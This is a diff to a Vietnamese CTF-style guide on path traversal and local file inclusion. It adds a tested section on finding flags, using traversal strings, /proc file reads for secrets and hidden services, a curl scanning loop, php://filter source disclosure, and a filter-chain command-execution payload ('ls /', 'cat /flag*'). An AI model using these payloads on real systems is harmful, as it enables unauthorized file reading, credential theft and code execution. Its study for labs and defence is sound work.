@@ -6,7 +6,7 @@ Khi tệp đó không chỉ được đọc mà còn được **chạy như mã*
 
 ![Đi ngược ra khỏi thư mục được phép bằng ../](hinh-anh/di-ra-ngoai-thu-muc.svg)
 
-> **Môi trường đã chạy thử:** PHP 8.3 với Apache 2.4 (image `php:8.3-apache`), Python 3.12 với Flask 3.1, Node.js 22 với Express 5.3, Nginx 1.31, Apache 2.4.49 và 2.4.50, Python trên Windows 11. Mọi payload trong trang đều đã chạy, chỗ nào chưa thử sẽ ghi rõ "chưa thử".
+> **Môi trường đã chạy thử:** PHP 8.3 với Apache 2.4 (image `php:8.3-apache`), Python 3.12 với Flask 3.1, Node.js 22 với Express 5.3, Nginx 1.31, Apache 2.4.49 và 2.4.50, Python trên Windows 11. Mọi payload trong trang đều đã chạy, chỗ nào chưa thử sẽ ghi rõ "chưa thử". Mục [Lấy flag](#lấy-flag) chạy trên một lab cất flag thật ở tệp gốc, tệp tên ngẫu nhiên, tệp gắn từ ngoài vào, mã nguồn PHP và một dịch vụ nội bộ.
 
 ## Mục lục
 
@@ -201,6 +201,8 @@ Tệp dùng để xác nhận lỗi: `C:\Windows\win.ini` (bắt đầu bằng `
 | `/proc/self/cwd/` | Lối tắt tới thư mục làm việc của ứng dụng: `/proc/self/cwd/app.py`, `/proc/self/cwd/.env` |
 | `/proc/self/environ` | Biến môi trường: `FLAG`, `SECRET_KEY`, mật khẩu cơ sở dữ liệu. Xem lưu ý bên dưới |
 | `/proc/self/status` | Dòng `Uid:` cho biết tiến trình chạy bằng user nào |
+| `/proc/self/mountinfo` | Tệp và thư mục gắn từ ngoài vào container, lộ cả tên tệp flag được gắn vào. Xem [Lấy flag](#lấy-flag) |
+| `/proc/N/cmdline` (N từ 1 đến khoảng 50) | Lệnh của các tiến trình khác, lộ dịch vụ phụ chạy cùng máy |
 | `/proc/net/tcp`, `/proc/net/fib_trie` | Các cổng đang lắng nghe (số cổng viết dạng hex) và địa chỉ IP nội bộ, hữu ích khi muốn [SSRF](../SSRF/README.md) tiếp |
 | `/etc/hosts` | Tên các container khác trong cùng mạng |
 | `.env`, `config.php`, `settings.py`, `config.js`, `application.properties` | Khoá bí mật, mật khẩu |
@@ -219,15 +221,80 @@ Tệp `environ` và `cmdline` dùng ký tự null để ngăn cách, xem trong B
 - **Đầu ra bị lọc:** ứng dụng từ chối trả nội dung có chữ `FLAG`. Đọc qua `php://filter/convert.base64-encode/resource=/flag.txt`, chuỗi base64 không còn chữ `FLAG` nên lọt qua (đã thử).
 - **Nội dung nằm trong thẻ ảnh hoặc tệp tải về:** trình duyệt không hiện được, hãy xem phản hồi thô trong Burp hoặc bằng `curl`.
 - **Chỉ biết tệp có tồn tại hay không** (200 so với 404, hoặc thông báo lỗi khác nhau): vẫn dùng được để dò vị trí mã nguồn và tên tệp, rồi tìm tính năng khác in được nội dung.
-- **Không liệt kê được thư mục:** `include` hay `file_get_contents` một thư mục đều thất bại (đã thử). Tên tệp flag ngẫu nhiên thì phải lên RCE, xem [Từ LFI lên RCE](LFI-Len-RCE.md).
+- **Không liệt kê được thư mục:** `include` hay `file_get_contents` một thư mục đều thất bại (đã thử). Trước khi tính chuyện lên RCE, hãy tìm tên tệp qua `/proc/self/mountinfo` và các tệp ở [bước 2 của mục Lấy flag](#bước-2-tìm-tên-tệp-khi-không-liệt-kê-được-thư-mục). Ngoại lệ: tệp được đọc qua curl hoặc qua `java.net.URL` với `file:///` thì đọc một thư mục lại ra danh sách tệp (đã thử), xem [SSRF](../SSRF/README.md#lấy-flag).
 
 Có kỹ thuật đọc từng ký tự dựa vào lỗi tràn bộ nhớ của PHP (filter chain oracle) khi trang không in gì cả. Nó gửi hàng nghìn request và cố tình làm PHP cạn bộ nhớ, nên repo này không đưa vào.
 
 ## Lấy flag
 
-1. Thử các vị trí hay gặp: `/flag`, `/flag.txt`, `/app/flag.txt`, `/home/ctf/flag.txt`, `/proc/self/cwd/flag.txt`, và biến `FLAG` trong `/proc/self/environ`.
-2. Không thấy thì đọc mã nguồn trước: `/proc/self/cmdline` cho biết tệp chính, rồi đọc tệp đó qua `/proc/self/cwd/`. Mã nguồn thường chỉ thẳng flag nằm ở đâu.
-3. Tên tệp flag ngẫu nhiên (ví dụ `/flag-8f3a1c.txt`) thì không đoán được, phải tìm đường lên RCE: [Từ LFI lên RCE](LFI-Len-RCE.md), rồi xem tiếp [Sau khi có RCE](../00-Phuong-Phap/06-Sau-Khi-Co-RCE.md).
+Đọc được `/etc/passwd` mới chỉ chứng minh có lỗi. Flag có khi nằm ở chỗ quen thuộc, có khi mang tên ngẫu nhiên, nằm trong mã PHP, trong biến môi trường, hay ở một dịch vụ chỉ nghe trong máy. Mọi bước dưới đây đã chạy trên PHP 8.3 với Apache, qua ba kiểu trang lỗi: `file_get_contents` (đọc thô), `include` nguyên đường dẫn, và `include` tự thêm đuôi `.php`. Flag thật được cất ở đủ các chỗ vừa kể, kể cả một tệp gắn từ ngoài vào container.
+
+### Bước 1: thử những chỗ quen thuộc
+
+```text
+../../../../flag.txt
+../../../../flag
+../../../../app/flag.txt
+../../../../home/ctf/flag.txt
+../../../../proc/self/cwd/flag.txt
+../../../../var/www/html/flag.php
+```
+
+Thừa `../` cũng không sao: tới thư mục gốc `/` rồi thì `..` vẫn là `/`. Kết quả thử: dòng đầu ra flag ngay.
+
+### Bước 2: tìm tên tệp khi không liệt kê được thư mục
+
+`include` hay `file_get_contents` một thư mục đều thất bại (đã thử: `Not a directory`, `Is a directory`). Thay vào đó, đọc những tệp tự kể ra tên tệp khác:
+
+| Đọc tệp | Lộ ra gì | Kết quả thử |
+|---|---|---|
+| `/proc/self/mountinfo` | Mọi tệp và thư mục được gắn từ ngoài vào container. Cột thứ 5 là đường dẫn bên trong | Một dòng chứa `/flag_mount_51d3.txt ro,noatime`, tên tệp flag mà không cách nào đoán được |
+| `/proc/1/cmdline` đến `/proc/50/cmdline` | Lệnh của từng tiến trình, kể cả dịch vụ phụ | PID 7 là `php -S 127.0.0.1:8080 -t /internal`: một dịch vụ nội bộ, kèm luôn thư mục mã nguồn của nó |
+| `/proc/net/tcp` | Các cổng đang nghe (cột `st` bằng `0A`) | `0100007F:1F90`, tức `127.0.0.1:8080` |
+| `/start.sh`, `/entrypoint.sh`, `/docker-entrypoint.sh`, `/app/start.sh` | Script khởi động container, hay chép flag hoặc chạy dịch vụ phụ | `/start.sh` lộ đúng lệnh `php -S` ở trên |
+| `/proc/self/cmdline` | Lệnh chạy ứng dụng, lộ tệp mã nguồn chính | Với Apache chỉ ra `apache2 -DFOREGROUND`. Gặp vậy thì đọc cấu hình Apache trong [Tệp nên đọc](#tệp-nên-đọc) để biết thư mục web |
+
+Địa chỉ trong `/proc/net/tcp` viết bằng hex, byte của IP đảo ngược: `0100007F` tách thành `01 00 00 7F`, đọc ngược là `7F.00.00.01`, tức `127.0.0.1`. Cổng `1F90` đổi sang thập phân là 8080. Dòng `00000000:0050` là cổng 80 trên mọi địa chỉ, chính là Apache.
+
+Quét `cmdline` chỉ tốn vài chục request, giữ nhịp chậm là được:
+
+```bash
+for i in $(seq 1 50); do
+  printf '%s: ' "$i"
+  curl -s "http://target/read.php?file=../../../../proc/$i/cmdline" | tr '\0' ' '
+  echo
+  sleep 0.2
+done
+```
+
+### Bước 3: flag nằm trong mã PHP
+
+Rất nhiều bài để flag trong một biến PHP, như `$flag = 'FLAG{...}';` trong `flag.php` hay `config.php`. Cách đọc tuỳ kiểu trang lỗi:
+
+| Kiểu trang lỗi | Đọc `flag.php` thế nào | Kết quả thử |
+|---|---|---|
+| `file_get_contents`, `readfile` (đọc thô) | `../flag.php` như tệp thường | Phản hồi có đủ mã nguồn, nhưng **trình duyệt hiện trang trắng**: nó coi `<?php` là một chú thích HTML hỏng và giấu đi tới dấu `>` tiếp theo. Xem bằng Burp, `curl` hoặc `view-source:` |
+| `include` nguyên đường dẫn | `php://filter/convert.base64-encode/resource=/var/www/html/flag.php` | Ra base64 của mã nguồn. Include thẳng thì mã chạy mà không in gì, trang trống trơn |
+| `include` tự thêm `.php` | `php://filter/convert.base64-encode/resource=flag` | PHP ghép thành `flag.php`, ra base64 của mã nguồn |
+
+Giải base64 bằng CyberChef hoặc `base64 -d` là thấy dòng `$flag = 'FLAG{...}';`.
+
+### Bước 4: flag ở dịch vụ nội bộ
+
+Bước 2 cho biết có một dịch vụ chỉ nghe ở `127.0.0.1:8080`, mã nguồn ở `/internal`. Dịch vụ chạy **chung máy** thì đọc thẳng mã nguồn của nó, khỏi cần gửi request nào:
+
+```text
+../../../../internal/flag.php
+../../../../internal/api.php
+```
+
+Kết quả thử: tệp đầu chứa nguyên flag. Tệp sau cho biết API chỉ trả flag khi nhận POST có JSON `{"hanh_dong":"lay_flag"}`, tức đúng thứ bạn cần nếu phải gửi request qua [SSRF](../SSRF/README.md#lấy-flag). Dịch vụ nằm ở **máy khác** (container khác) thì LFI không với tới mã nguồn, chỉ còn đường SSRF.
+
+### Bước 5: không lộ tên tệp, hoặc flag trong biến môi trường
+
+- `/proc/self/environ` trả về `Permission denied` dưới Apache (lý do ở [lưu ý phía trên](#tệp-nên-đọc)). Ứng dụng Flask, Node.js, `php -S` thì đọc bình thường.
+- Không tệp nào kể ra tên tệp flag: phải chạy được lệnh. Với `include` của PHP, đường ngắn nhất là [chuỗi filter](PHP-Wrappers.md#chuỗi-filter-chạy-mã-không-cần-tệp-nào). Trên trang tự thêm `.php`, đổi đuôi chuỗi thành `resource=` cộng tên một tệp có thật (bỏ đuôi `.php`), rồi gửi lệnh ở tham số `0`: `&0=ls /`, sau đó `&0=cat /flag*`. Kết quả thử: in ra mọi flag, theo sau là vài byte rác do chuỗi filter để lại, cứ mặc kệ.
+- Các đường khác lên RCE ở [Từ LFI lên RCE](LFI-Len-RCE.md). Có lệnh rồi thì tìm flag theo [Tìm và lấy flag](../00-Phuong-Phap/09-Tim-Va-Lay-Flag.md).
 
 ## Trang chi tiết
 
